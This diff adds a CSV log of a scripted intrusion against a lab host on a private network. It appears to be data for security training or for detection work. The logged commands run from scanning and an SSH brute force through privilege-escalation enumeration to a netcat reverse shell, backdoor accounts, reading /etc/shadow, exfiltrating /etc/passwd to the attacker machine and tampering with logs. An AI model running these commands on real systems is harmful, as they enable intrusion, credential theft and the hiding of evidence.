@@ -1,0 +1,29 @@
+Attack_Number,Start_Time,End_Time,Activity,Type,Command,Result
+1,2026-11-28T12:44:46.553090,2026-11-28T12:44:56.481605,Port & Service Scan,Suspicious,nmap -sV -p- 192.168.153.137,Executed - see output log
+2,2026-11-28T12:44:56.481933,2026-11-28T12:44:57.101951,Web Directory Enumeration,Suspicious,gobuster dir -u http://192.168.153.137 -w common.txt,Executed - see output log
+3,2026-11-28T12:44:57.102492,2026-11-28T12:45:00.556641,SSH Brute Force,Suspicious,hydra -l john -P custom_wordlist.txt ssh://192.168.153.137,Executed - see output log
+4,2026-11-28T12:45:00.556824,2026-11-28T12:45:00.850988,Successful SSH Login (verification),Suspicious,ssh john@192.168.153.137 'whoami',Executed - see output log
+5,2026-11-28T12:45:00.851454,2026-11-28T12:45:01.302445,Sudo Misconfiguration Enumeration,Suspicious,sudo -l,Executed - see output log
+6,2026-11-28T12:45:01.303254,2026-11-28T12:45:04.237508,SUID Binary Enumeration,Suspicious,find / -perm -u=s -type f,Executed - see output log
+6b,2026-11-28T12:45:04.237897,2026-11-28T12:45:06.427983,SUID Binaries (excluding Snap sandboxed paths),Suspicious,find / -perm -u=s -type f | grep -v snap,Executed - see output log
+6c,2026-11-28T12:45:06.428237,2026-11-28T12:45:07.368746,Writable System Files Enumeration,Suspicious,find / -writable -type f | grep -v /proc|/snap,Executed - see output log
+6d,2026-11-28T12:45:07.369115,2026-11-28T12:45:10.674622,Linux Capabilities Enumeration,Suspicious,getcap -r /,Executed - see output log
+7,2026-11-28T12:45:10.674944,2026-11-28T12:57:24.853824,Sudo/SUID/Capability PrivEsc Attempt (GTFOBins),Suspicious,"Review the output of steps 6, 6b, 6c, and 6d above. SSH in manually and attempt privilege escalation using any exploitable SUID binary, writable file, or capability found (cross-reference with GTFOBins: https://gtfobins.github.io/).
+  ssh john@192.168.153.137",Manual step performed
+8,2026-11-28T12:57:24.854170,2026-11-28T12:57:25.200750,Writable /etc/passwd Check,Suspicious,ls -la /etc/passwd,Executed - see output log
+9,2026-11-28T12:57:25.201377,2026-11-28T12:57:25.504396,Cron Jobs Writable Check,Suspicious,find /etc/cron* -writable,Executed - see output log
+10,2026-11-28T12:57:25.504990,2026-11-28T12:58:23.395459,LinPEAS Enumeration,Suspicious,"On Kali, serve linpeas.sh via a simple HTTP server, then on the target run:
+  wget http://192.168.153.129:8000/linpeas.sh && chmod +x linpeas.sh && ./linpeas.sh",Manual step performed
+11,2026-11-28T12:58:23.395866,2026-11-28T12:58:23.777435,Backdoor User Creation,Suspicious,sudo useradd -m backdoor_user,Executed - see output log
+12,2026-11-28T12:58:23.777904,2026-11-28T12:58:24.019588,SSH authorized_keys Backdoor,Suspicious,echo <kali_pubkey> >> ~/.ssh/authorized_keys,Executed - see output log
+13,2026-11-28T12:58:24.019889,2026-11-28T12:58:24.358948,Cron Reverse Shell Persistence,Suspicious,crontab entry for reverse shell,Executed - see output log
+14,2026-11-28T12:58:24.359283,2026-11-28T12:58:33.520678,Netcat Reverse Shell,Suspicious,"On Kali: nc -lvnp 4446
+On target (via SSH session): bash -i >& /dev/tcp/192.168.153.129/4446 0>&1",Manual step performed
+15,2026-11-28T12:58:33.521108,2026-11-28T12:58:33.983510,Sensitive File Access,Suspicious,cat /etc/shadow,Executed - see output log
+16,2026-11-28T12:58:33.983917,2026-11-28T12:58:34.234108,Web Defacement,Suspicious,modify index.html,Executed - see output log
+17,2026-11-28T12:58:34.234405,2026-11-28T12:58:37.040471,Data Exfiltration via SCP,Suspicious,"On Kali:
+  scp john@192.168.153.137:/etc/passwd ./exfiltrated_passwd",Manual step performed
+18,2026-11-28T12:58:37.040762,2026-11-28T12:58:38.169356,Data Exfiltration via Netcat (HTTP-style transfer),Suspicious,"On Kali: nc -lvnp 9000 > exfiltrated_via_transfer.txt
+On target (via SSH session): cat /etc/passwd | nc 192.168.153.129 9000",Manual step performed
+19,2026-11-28T12:58:38.169650,2026-11-28T12:58:38.521391,Bash History Clearing,Suspicious,history -c; rm ~/.bash_history,Executed - see output log
+20,2026-11-28T12:58:38.521952,2026-11-28T12:58:38.894216,Auth Log Tampering,Suspicious,sed -i delete backdoor_user lines from auth.log,Executed - see output log
